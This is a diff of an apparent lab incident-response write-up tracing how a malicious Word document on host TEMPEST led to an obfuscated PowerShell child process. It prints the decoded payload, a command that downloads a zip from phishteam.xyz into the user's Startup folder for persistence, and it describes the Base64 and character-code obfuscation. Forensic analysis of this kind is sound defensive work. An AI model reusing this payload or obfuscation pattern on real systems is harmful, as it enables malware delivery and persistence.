@@ -1,54 +1,102 @@
 # Initial Access – Malicious Document Analysis
 
-## 1. Investigation Overview
+## 1. Overview
 
-The initial investigation focused on identifying how the attacker gained access to the compromised workstation.
+The first question is how the attacker got onto the workstation. The answer is in one Sysmon process creation event and the chain it started.
 
-The incident involved a malicious Microsoft Word document downloaded through Google Chrome. The document was subsequently executed and initiated a chain of suspicious processes.
+Evidence: `Evidence/02-Initial-Access/`, four screenshots.
 
-## 2. Investigation Objectives
+## 2. The document
 
-- Identify the malicious document.
-- Examine how the document was executed.
-- Investigate the process creation events associated with Microsoft Word.
-- Identify suspicious child processes.
-- Establish the initial execution chain.
+Filtering `sysmon.csv` in Timeline Explorer on `winword.exe` with `Event Id = 1` leaves a single row, `2022-06-20 17:...`, Map Description `Process creation`, User Name `TEMPEST\benimaru`.
 
-## 3. Evidence Analysis
+The event's own fields:
 
-### 3.1 Malicious Document
+| Field | Value |
+| --- | --- |
+| `UtcTime` | `2022-06-20 17:13:12.410` |
+| `ProcessGuid` | `4bbef3ae-aaa8-62b0-2e0a-000000000700` |
+| `ProcessId` | `496` |
+| `Image` | `C:\Program Files (x86)\Microsoft Office\root\Office16\WINWORD.EXE` |
+| `FileVersion` | `16.0.14026.20302` |
+| `Company` | `Microsoft Corporation` |
+| `OriginalFileName` | `WinWord.exe` |
+| `CurrentDirectory` | `C:\Users\benimaru\Downloads\` |
+| `User` | `TEMPEST\benimaru` |
 
-The investigation identified a malicious document involved in the initial compromise.
+The command line is where the document appears:
 
-![Malicious Document](../../Evidence/02-Initial-Access/Malicious-Document1.png.png)
+```text
+"C:\Program Files (x86)\Microsoft Office\Root\Office16\WINWORD.EXE" /n "C:\Users\benimaru\Downloads\free_magicales.docx" /o "#####"
+```
 
-### 3.2 Microsoft Word Execution
+`free_magicales.docx`, in the user's Downloads folder, opened by Word at `17:13:12`. A `.docx` name is not evidence of anything by itself, and nothing in this repository shows the document's contents. What follows is what makes it the entry point.
 
-The document was opened using Microsoft Word. Its execution is an important starting point for investigating the subsequent process activity.
+One inconsistency worth recording rather than smoothing over: the grid's `Process Id` column shows `2800` for this row while the event data in the same row says `ProcessId 496`. The next step searches on `496`, and the search returns results, so `496` is the value that behaves as Word's process ID.
 
-![Word Execution](../../Evidence/02-Initial-Access/Word-Execution2.png.png)
+### Evidence
 
-### 3.3 Sysmon Process Creation Events
+![Malicious document](../../Evidence/02-Initial-Access/Malicious-Document1.png.png)
 
-Sysmon Event ID 1 records process creation activity. These events help identify the processes launched during the document execution.
+![Word execution](../../Evidence/02-Initial-Access/Word-Execution2.png.png)
 
-![Sysmon Process Creation](../../Evidence/02-Initial-Access/Sysmon-Process-Creation3.png.png)
+## 3. The child process
 
-### 3.4 Additional Process Creation Evidence
+Searching the CSV for `ParentProcessID: 496, ParentProcessGUID: 4bbef3ae-aaa8-62b0-2e0a-000000000700` returns the process Word created.
 
-Additional process creation events were examined to investigate the execution chain and identify suspicious activity.
+Its command line is not readable at first glance, because it is built at runtime instead of being written out:
 
-![Additional Sysmon Events](../../Evidence/02-Initial-Access/Sysmon-Process-Creation4.png.png)
+```text
+...char]58+[char]58+[char]58+[UTF8.GetString([System.Convert]::'+[char]58+'FromBase64String('+[char]34+'JFwcD1...']34+')')))))|./../../../../../../../../../../../../../../Windows/System32/mpsigstub.exe"
+```
 
-## 4. Key Observations
+Two things are happening in that string.
 
-- A malicious Microsoft Word document was involved in the initial access stage.
-- Google Chrome was associated with downloading the document.
-- Microsoft Word executed the document.
-- Sysmon process creation events provide evidence for investigating the subsequent execution chain.
+The command assembles itself from character codes: `[char]58` is a colon, and `[System.Convert]::FromBase64String(...)` decodes a blob that is spliced into the command line. A command line written this way defeats simple string matching, because the string that matters never appears in the log in readable form.
 
-## 5. Investigation Status
+The tail is a path traversal ending at `Windows\System32\mpsigstub.exe`. `mpsigstub.exe` is a signed Microsoft binary, and it is used here to host the PowerShell command so that the parent of the payload is a trusted executable rather than something obvious.
 
-**Initial Access:** Malicious document execution identified.
+### Evidence
 
-Further analysis of the process chain is documented in the Stage 2 Execution investigation.
+![Child process creation](../../Evidence/02-Initial-Access/Sysmon-Process-Creation3.png.png)
+
+## 4. Decoding the payload
+
+The Base64 blob was decoded in CyberChef with the `From Base64` operation (`A-Za-z0-9+/=` alphabet, `Remove non-alphabet chars` checked). 318 bytes in, 238 bytes out:
+
+```powershell
+$app=[Environment]::GetFolderPath("ApplicationData");cd "$app\Microsoft\Windows\Start Menu\Programs\Startup"; iwr http://phishteam.xyz/02dcf07/update.zip -outfile update.zip; Expand-Archive .\update.zip -DestinationPath .; rm update.zip;
+```
+
+Read in order, the command:
+
+1. Resolves the user's roaming `AppData` path.
+2. Changes directory to `...\Microsoft\Windows\Start Menu\Programs\Startup`, the per-user Startup folder.
+3. Downloads `http://phishteam.xyz/02dcf07/update.zip` into it.
+4. Expands the archive in place.
+5. Deletes the zip.
+
+That single line does two jobs. Downloading into the Startup folder means whatever the archive contains runs at every logon, which is persistence. Downloading at all means the document is only the first stage.
+
+### Evidence
+
+![CyberChef Base64 decode](../../Evidence/02-Initial-Access/Sysmon-Process-Creation4.png.png)
+
+## 5. What is proven and what is inferred
+
+Proven by the evidence:
+
+* `free_magicales.docx` was opened by `WINWORD.EXE` under `TEMPEST\benimaru` at `2022-06-20 17:13:12.410`.
+* Word created a child process whose command line decodes to the PowerShell above.
+* That PowerShell downloads a zip from `phishteam.xyz` into the Startup folder.
+
+Inferred, and not shown by anything in this repository:
+
+* How the document caused the child process. A macro is the usual mechanism for Word, but no VBA was extracted here, so the exact trigger is not documented.
+* What the zip contained. The next stage picks up the archive being written and what came out of it.
+
+The two entries in Sysmon event ID 2 (file creation time changed) in the preparation counts are a reminder that timestamps on this host may have been altered, so the `2022-06-20` times are used as recorded rather than assumed pristine.
+
+## 6. Next stage
+
+The download lands on disk and executes. That is documented in `03-Stage-2-Execution/analysis.md`, where the file creation event names the archive in the Startup folder and the next download uses `certutil`.
